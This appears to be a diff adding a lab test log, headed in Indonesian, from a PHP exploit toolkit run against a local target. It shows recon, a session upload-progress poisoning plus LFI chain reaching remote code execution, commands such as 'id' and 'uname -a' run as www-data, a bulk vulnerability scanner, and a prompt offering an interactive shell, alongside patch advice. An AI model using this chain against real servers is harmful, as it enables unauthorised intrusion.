@@ -1,0 +1,249 @@
+===================================================================
+ HASHIL UJI php2shell (CVE-2026-109619) - 2026-12-01T22:07:08Z
+ Target: http://127.0.0.1:8090
+ Chain : session injection -> LFI (view.php) -> RCE -> shell
+ Upload form / upload.php: TIDAK ADA
+===================================================================
+
+[0] Recon debug.php:
+    PHP: 8.4.26
+    upload_progress.enabled: 1
+    upload_progress.cleanup: 
+    save_path: /var/lib/php/sessions
+    Session dir writable: YES
+
+[1] HTTP status endpoint:
+    /          -> 200
+    /view.php  -> 200
+    /debug.php -> 200
+
+[2] CVE-2026-109619 probe (session_inject -> RFC1867 -> sentinel):
+    
+    [96m[1m░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓███████▓▒░▒▓███████▓▒░ ░▒▓███████▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓███████▓▒░░▒▓████████▓▒░▒▓███████▓▒░░▒▓██████▓▒░ ░▒▓██████▓▒░░▒▓████████▓▒░▒▓██████▓▒░ ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓████████▓▒░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓████████▓▒░▒▓████████▓▒░[0m
+    [2m                                                                             PHP CVE Research Toolkit  v2.0.0   4nuxd[0m
+    [2m                                                                                  CVE-2026-109618  ·  CVE-2026-109619[0m
+    
+    
+    
+      [96m▸[0m  [1mPre-RINIT Session Deserialisation  [2m(CVE-2026-109619)[0m[0m
+          [2mRFC1867 upload-progress fires __wakeup() before php_request_startup()[0m
+    
+        [96m·[0m  RFC1867 rfc1867_callback reads session pre-RINIT on unpatched PHP
+        [96m·[0m  Patch (8.4.27): incomplete_classes_only mode blocks deserialisation
+    
+      [96m⠋[0m  [2mStage 1 - injecting session object…[0m                                                                                                          [92m✔[0m  Session object injected
+      [96m⠋[0m  [2mStage 2 - triggering RFC1867 callback…[0m                                                                                                          [92m✔[0m  RFC1867 upload trigger sent
+      [96m⠋[0m  [2mStage 3 - reading sentinel…[0m     [95m⠙[0m  [2mStage 3 - reading sentinel…[0m     [94m⠹[0m  [2mStage 3 - reading sentinel…[0m     [92m⠸[0m  [2mStage 3 - reading sentinel…[0m     [93m⠼[0m  [2mStage 3 - reading sentinel…[0m     [96m⠴[0m  [2mStage 3 - reading sentinel…[0m     [95m⠦[0m  [2mStage 3 - reading sentinel…[0m                                                                                                          [92m✔[0m  Sentinel retrieved
+    
+      [2m──────────────────────────────────────────────────────────────────────────────────────────────────[0m
+    
+      [91m[1m  ✖  VULNERABLE   [0m
+    
+        [91m✖[0m  __wakeup() / __destruct() ran PRE-RINIT
+          [2m•[0m  [2mRFC1867 callback deserialised session object BEFORE RINIT[0m
+          [2m•[0m  [2mExact CVE-2026-109619 attack surface confirmed[0m
+    
+        [2mCommand       [0m  'id'
+    
+      [2m──────────────────────────────────────────────────────────[0m
+      [92muid=33(www-data) gid=33(www-data) groups=33(www-data)[0m
+      [2m──────────────────────────────────────────────────────────[0m
+    
+        [93m![0m  Fix: upgrade to PHP >= 8.4.27
+    
+        [2mSID           [0m  3c6e641iwnbev5fmmu1fehphmi
+        [2mMarker        [0m  koi5t387
+        [2mSess          [0m  /var/lib/php/sessions/sess_3c6e641iwnbev5fmmu1fehphmi
+    
+
+[3] EXPLOIT (session injection + LFI) -c 'id':
+    
+    [96m[1m░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓███████▓▒░▒▓███████▓▒░ ░▒▓███████▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓███████▓▒░░▒▓████████▓▒░▒▓███████▓▒░░▒▓██████▓▒░ ░▒▓██████▓▒░░▒▓████████▓▒░▒▓██████▓▒░ ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓████████▓▒░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓████████▓▒░▒▓████████▓▒░[0m
+    [2m                                                                             PHP CVE Research Toolkit  v2.0.0   4nuxd[0m
+    [2m                                                                                  CVE-2026-109618  ·  CVE-2026-109619[0m
+    
+    
+    
+      [96m▸[0m  [1mSession Upload Progress Poisoning + LFI  [2m(CVE-2026-109619)[0m[0m
+          [2mPHP_SESSION_UPLOAD_PROGRESS writes payload → LFI executes it[0m
+    
+      [96m⠋[0m  [2mProbing target configuration…[0m                                                                                                      
+      [2m──────────────────────────────────────────────────────────[0m
+      [1m[96m  TARGET RECON[0m
+      [2m──────────────────────────────────────────────────────────[0m
+        [2mPHP Version   [0m  8.4.26
+        [2mupload_progress[0m  [92mON  ✔[0m  [2m(required for chain)[0m
+        [2mcleanup       [0m  Off
+        [2mSession path  [0m  /var/lib/php/sessions
+        [2mSession writable[0m  [92mYES ✔[0m
+        [2mLFI (view.php)[0m  [92mWORKING ✔[0m
+      [2m──────────────────────────────────────────────────────────[0m
+    
+        [96m·[0m  Command: [93m'id'[0m
+        [2mSID           [0m  8q4e4rfesdnq1tibq7esamtzd8
+        [2mSess file     [0m  /var/lib/php/sessions/sess_8q4e4rfesdnq1tibq7esamtzd8
+    
+        [96m[1/2][0m  Injecting payload via multipart upload
+        [92m✔[0m  POST /view.php → HTTP 200
+        [96m[2/2][0m  Triggering LFI to execute injected PHP
+    
+      [2m──────────────────────────────────────────────────────────────────────────────────────────────────[0m
+    
+      [91m[1m  ✖  RCE CONFIRMED[0m
+    
+        [92m✔[0m  PHP code executed via session upload progress + LFI chain
+    
+      [2m──────────────────────────────────────────────────────────────[0m
+      [92muid=33(www-data) gid=33(www-data) groups=33(www-data)[0m
+      [2m──────────────────────────────────────────────────────────────[0m
+    
+          [2m•[0m  [2mPHP_SESSION_UPLOAD_PROGRESS value written to disk by upload-progress handler[0m
+          [2m•[0m  [2mSession file included via LFI and PHP code executed[0m
+        [93m![0m  Fix: PHP >= 8.4.27  OR  session.upload_progress.enabled=0
+    
+
+[4] EXPLOIT -c 'whoami && pwd && uname -a':
+    
+    [96m[1m░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓███████▓▒░▒▓███████▓▒░ ░▒▓███████▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓███████▓▒░░▒▓████████▓▒░▒▓███████▓▒░░▒▓██████▓▒░ ░▒▓██████▓▒░░▒▓████████▓▒░▒▓██████▓▒░ ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓████████▓▒░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓████████▓▒░▒▓████████▓▒░[0m
+    [2m                                                                             PHP CVE Research Toolkit  v2.0.0   4nuxd[0m
+    [2m                                                                                  CVE-2026-109618  ·  CVE-2026-109619[0m
+    
+    
+    
+      [96m▸[0m  [1mSession Upload Progress Poisoning + LFI  [2m(CVE-2026-109619)[0m[0m
+          [2mPHP_SESSION_UPLOAD_PROGRESS writes payload → LFI executes it[0m
+    
+      [96m⠋[0m  [2mProbing target configuration…[0m                                                                                                      
+      [2m──────────────────────────────────────────────────────────[0m
+      [1m[96m  TARGET RECON[0m
+      [2m──────────────────────────────────────────────────────────[0m
+        [2mPHP Version   [0m  8.4.26
+        [2mupload_progress[0m  [92mON  ✔[0m  [2m(required for chain)[0m
+        [2mcleanup       [0m  Off
+        [2mSession path  [0m  /var/lib/php/sessions
+        [2mSession writable[0m  [92mYES ✔[0m
+        [2mLFI (view.php)[0m  [92mWORKING ✔[0m
+      [2m──────────────────────────────────────────────────────────[0m
+    
+        [96m·[0m  Command: [93m'whoami && pwd && uname -a'[0m
+        [2mSID           [0m  op4vxphakk82ja5k17mmpei2ry
+        [2mSess file     [0m  /var/lib/php/sessions/sess_op4vxphakk82ja5k17mmpei2ry
+    
+        [96m[1/2][0m  Injecting payload via multipart upload
+        [92m✔[0m  POST /view.php → HTTP 200
+        [96m[2/2][0m  Triggering LFI to execute injected PHP
+    
+      [2m──────────────────────────────────────────────────────────────────────────────────────────────────[0m
+    
+      [91m[1m  ✖  RCE CONFIRMED[0m
+    
+        [92m✔[0m  PHP code executed via session upload progress + LFI chain
+    
+      [2m──────────────────────────────────────────────────────────────[0m
+      [92mwww-data[0m
+      [92m/var/www/html[0m
+      [92mLinux 59d6a6bce902 6.8.0-147-generic #147-Ubuntu SMP PREEMPT_DYNAMIC Thu Sep 24 11:33:16 UTC 2026 x86_64 GNU/Linux[0m
+      [2m──────────────────────────────────────────────────────────────[0m
+    
+          [2m•[0m  [2mPHP_SESSION_UPLOAD_PROGRESS value written to disk by upload-progress handler[0m
+          [2m•[0m  [2mSession file included via LFI and PHP code executed[0m
+        [93m![0m  Fix: PHP >= 8.4.27  OR  session.upload_progress.enabled=0
+    
+
+[5] BULK SCAN (non-interactive - jawab n saat prompt shell):
+    
+    [96m[1m░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓███████▓▒░▒▓███████▓▒░ ░▒▓███████▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░     ░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓███████▓▒░░▒▓████████▓▒░▒▓███████▓▒░░▒▓██████▓▒░ ░▒▓██████▓▒░░▒▓████████▓▒░▒▓██████▓▒░ ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓█▓▒░             ░▒▓█▓▒░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░      ░▒▓█▓▒░      ░▒▓█▓▒░[0m
+    [96m[1m░▒▓█▓▒░      ░▒▓█▓▒░░▒▓█▓▒░▒▓█▓▒░     ░▒▓████████▓▒░▒▓███████▓▒░░▒▓█▓▒░░▒▓█▓▒░▒▓████████▓▒░▒▓████████▓▒░▒▓████████▓▒░[0m
+    [2m                                                                             PHP CVE Research Toolkit  v2.0.0   4nuxd[0m
+    [2m                                                                                  CVE-2026-109618  ·  CVE-2026-109619[0m
+    
+    
+    
+      [96m▸[0m  [1mBulk URL Scanner  [2m(CVE-2026-109619)[0m[0m
+          [2mConcurrent scan of 1 target(s) for upload-progress + LFI RCE[0m
+    
+        [2mTargets       [0m  1
+        [2mWorkers       [0m  2
+        [2mLFI ep        [0m  /view.php
+        [2mUpload ep     [0m  /view.php
+    
+    
+    
+      [96m▸[0m  [1mSession Upload Progress Poisoning + LFI  [2m(CVE-2026-109619)[0m[0m
+          [2mPHP_SESSION_UPLOAD_PROGRESS writes payload → LFI executes it[0m
+    
+      [96m⠋[0m  [2mProbing target configuration…[0m                                                                                                      
+      [2m──────────────────────────────────────────────────────────[0m
+      [1m[96m  TARGET RECON[0m
+      [2m──────────────────────────────────────────────────────────[0m
+        [2mPHP Version   [0m  8.4.26
+        [2mupload_progress[0m  [92mON  ✔[0m  [2m(required for chain)[0m
+        [2mcleanup       [0m  Off
+        [2mSession path  [0m  /var/lib/php/sessions
+        [2mSession writable[0m  [92mYES ✔[0m
+        [2mLFI (view.php)[0m  [92mWORKING ✔[0m
+      [2m──────────────────────────────────────────────────────────[0m
+    
+        [96m·[0m  Command: [93m'echo php2shell_ok'[0m
+        [2mSID           [0m  bz0z25fhyezjer6qx01d2nyu1j
+        [2mSess file     [0m  /var/lib/php/sessions/sess_bz0z25fhyezjer6qx01d2nyu1j
+    
+        [96m[1/2][0m  Injecting payload via multipart upload
+        [92m✔[0m  POST /view.php → HTTP 200
+        [96m[2/2][0m  Triggering LFI to execute injected PHP
+    
+      [2m──────────────────────────────────────────────────────────────────────────────────────────────────[0m
+    
+      [91m[1m  ✖  RCE CONFIRMED[0m
+    
+        [92m✔[0m  PHP code executed via session upload progress + LFI chain
+    
+      [2m──────────────────────────────────────────────────────────────[0m
+      [92mphp2shell_ok[0m
+      [2m──────────────────────────────────────────────────────────────[0m
+    
+          [2m•[0m  [2mPHP_SESSION_UPLOAD_PROGRESS value written to disk by upload-progress handler[0m
+          [2m•[0m  [2mSession file included via LFI and PHP code executed[0m
+        [93m![0m  Fix: PHP >= 8.4.27  OR  session.upload_progress.enabled=0
+    
+      [96m████████████████████████████████████[2m[0m  [1m100%[0m  [2m1/1 scanned  [91m1 vuln[0m[0m   
+    
+    
+      [1m[96m#  [0m  [2m│[0m  [1m[96mURL                                       [0m  [2m│[0m  [1m[96mPHP     [0m  [2m│[0m  [1m[96mupload_progress [0m  [2m│[0m  [1m[96mLFI    [0m  [2m│[0m  [1m[96mRCE             [0m
+      [2m─────────────────────────────────────────────────────────────────────────────────────────────────────────────────────[0m
+      [91m1  [0m  [2m│[0m  [93mhttp://127.0.0.1:8090                     [0m  [2m│[0m  [2m8.4.26  [0m  [2m│[0m  [2m                [0m  [2m│[0m  [2m       [0m  [2m│[0m  [2m                [0m
+                                                                 [92mON[0m             [92mYES[0m   [91m[1m✘ VULNERABLE[0m
+    
+      [2m──────────────────────────────────────────────────────────────────────────────────────────────────[0m
+    
+      [91m[1m  ✖  VULNERABLE   [0m  [91m[1m1[0m of 1 targets vulnerable
+    
+      [96mOpen interactive shell on a vulnerable target?[0m [2m[Y/n][0m:     [96m·[0m  Exiting - no escalation
+
+===================================================================
+ SELESAI. Target vulnerable bila exploit mencetak RCE CONFIRMED
+ dan scan menandai VULNERABLE (bukan PATCHED).
+===================================================================
